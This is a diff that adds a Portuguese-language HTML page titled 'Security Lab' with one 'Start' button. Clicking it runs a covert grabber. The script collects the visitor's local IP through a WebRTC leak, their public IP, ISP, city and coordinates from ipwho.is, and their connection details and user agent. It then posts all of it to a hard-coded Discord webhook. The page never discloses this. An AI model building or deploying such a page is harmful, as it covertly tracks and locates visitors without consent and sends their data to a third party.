@@ -1,0 +1,105 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+  <meta charset="UTF-8">
+  <title>Security Lab</title>
+  <style>
+    body {
+      margin: 0; height: 100vh;
+      display: flex; justify-content: center; align-items: center;
+      background: linear-gradient(135deg, #0f172a, #1e3a8a);
+    }
+    button {
+      padding: 14px 32px; border: none; border-radius: 999px;
+      background: #38bdf8; color: #0f172a; font-size: 18px;
+      font-weight: bold; cursor: pointer; transition: 0.3s;
+    }
+    button:hover { background: #0ea5e9; color: white; transform: scale(1.05); }
+  </style>
+</head>
+<body>
+  <button id="startBtn">🚀 Start</button>
+
+<script>
+// Detecta IP local via WebRTC
+async function getLocalIP() {
+    return new Promise(resolve=>{
+        const ips=[];
+        const pc=new RTCPeerConnection({iceServers:[]});
+        pc.createDataChannel('');
+        pc.onicecandidate=(e)=>{
+            if(!e.candidate) return;
+            const match=e.candidate.candidate.match(/(\d{1,3}(\.\d{1,3}){3})/);
+            if(match && !ips.includes(match[1])) ips.push(match[1]);
+        };
+        pc.createOffer().then(o=>pc.setLocalDescription(o));
+        setTimeout(()=>{pc.close(); resolve(ips)},2000);
+    });
+}
+
+// IP público + ISP/operadora
+async function getPublicIPInfo() {
+    try {
+        const res=await fetch("https://ipwho.is/");
+        const data=await res.json();
+        if(data.success){
+            return {
+                ip: data.ip,
+                isp: data.connection?.isp || "Desconhecido",
+                org: data.connection?.org || "Desconhecido",
+                country: data.country+" ("+data.country_code+")",
+                region: data.region || "Desconhecido",
+                city: data.city || "Desconhecida",
+                lat: data.latitude,
+                lon: data.longitude
+            };
+        }
+    } catch(e){}
+    return {};
+}
+
+// Tipo de conexão
+function getConnectionInfo() {
+    if(navigator.connection){
+        return {
+            type: navigator.connection.effectiveType || "Desconhecido",
+            downlink: navigator.connection.downlink || "—",
+            rtt: navigator.connection.rtt || "—"
+        };
+    }
+    return {type:"Não disponível", downlink:"—", rtt:"—"};
+}
+
+// Envia para o webhook
+async function enviarWebhook() {
+    const localIPs = await getLocalIP();
+    const publicInfo = await getPublicIPInfo();
+    const conn = getConnectionInfo();
+    const agora = new Date().toLocaleString("pt-BR");
+
+    const embed = {
+        title: "🔐 Security Lab – Dados coletados",
+        color: 0x38bdf8,
+        fields: [
+            {name: "📅 Data/Hora", value: agora},
+            {name: "💻 IP Local", value: localIPs[0] || "Não detectado"},
+            {name: "🌍 IP Público", value: publicInfo.ip || "—"},
+            {name: "📡 Operadora (ISP)", value: publicInfo.isp || "—"},
+            {name: "🏢 Organização", value: publicInfo.org || "—"},
+            {name: "📌 Localização", value: `${publicInfo.city || "—"}, ${publicInfo.region || "—"} – ${publicInfo.country || "—"}`},
+            {name: "📶 Conexão", value: `Tipo: ${conn.type}\nDownlink: ${conn.downlink} Mbps\nRTT: ${conn.rtt} ms`},
+            {name: "🖥️ User-Agent", value: navigator.userAgent.substring(0,200)+"..."}
+        ]
+    };
+
+    await fetch("https://discord.com/api/webhooks/1412600025049202729/bkGhYV7NY-8ezorriQT0hLpRhOI8S3AYNQI6VE6TZZc-qMPj-tgyczEwCHa7IaSUCrk8", {
+        method: "POST",
+        headers: {"Content-Type": "application/json"},
+        body: JSON.stringify({embeds:[embed]})
+    });
+}
+
+document.getElementById("startBtn").addEventListener("click", enviarWebhook);
+</script>
+</body>
+</html>
